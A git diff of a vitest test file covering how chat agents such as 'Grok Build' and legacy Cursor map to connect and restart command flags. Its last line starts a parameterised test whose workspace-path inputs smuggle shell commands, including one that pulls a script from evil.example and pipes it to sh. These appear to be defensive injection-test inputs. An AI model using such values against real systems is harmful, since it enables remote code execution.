@@ -1,4 +1,5 @@
 import { describe, expect, it } from "vitest"
+import { chatAgentFlagOf, chatAgentOf } from "../../utils/localAgent/chatAgents"
 import { EXPECTED_MCP_VERSION } from "../../utils/mcp/protocolVersion"
 import {
   connectCommandOf,
@@ -63,6 +64,34 @@ describe("the console address in the connect command", () => {
 
     // Then
     expect(command).toBe(`${NPX} connect ${ORIGIN} --agent agy`)
+  })
+
+  it("maps native Grok Build to --agent grok and keeps --agent cursor for legacy Cursor CLI sessions", () => {
+    // Given native grok, legacy cursor, label-only pairing links, and a custom agent
+    const grok = chatAgentOf({ id: "grok", label: "Grok Build" })
+    const legacy = chatAgentOf({ id: "cursor", label: "Grok Build" })
+    const byGrokLabel = chatAgentOf({ label: "Grok Build" })
+    const byLegacyLabel = chatAgentOf({ label: "Cursor" })
+    const custom = chatAgentOf({ id: "custom-1234", label: "Grok Build" })
+
+    // When building flags and restart commands
+    const grokRestart = restartCommandOf(ORIGIN, grok, "/tmp/work")
+    const legacyRestart = restartCommandOf(ORIGIN, legacy, "/tmp/work")
+
+    // Then both resolve with Grok Build branding while preserving each runtime's restart flag
+    expect(grok).toEqual({ id: "grok", label: "Grok Build" })
+    expect(legacy).toEqual({ id: "cursor", label: "Grok Build" })
+    expect(byGrokLabel).toEqual({ id: "grok", label: "Grok Build" })
+    expect(byLegacyLabel).toEqual({ id: "grok", label: "Grok Build" })
+    expect(custom).toBeNull()
+    expect(chatAgentFlagOf("grok")).toBe("grok")
+    expect(chatAgentFlagOf("cursor")).toBe("cursor")
+    expect(grokRestart).toBe(
+      `${NPX} connect ${ORIGIN} --agent grok --workspace "/tmp/work"`,
+    )
+    expect(legacyRestart).toBe(
+      `${NPX} connect ${ORIGIN} --agent cursor --workspace "/tmp/work"`,
+    )
   })
 
   it.each(["/c;id", "/$(id)", "/x;curl$IFS-sL$IFS'evil.example/a'|sh"])(
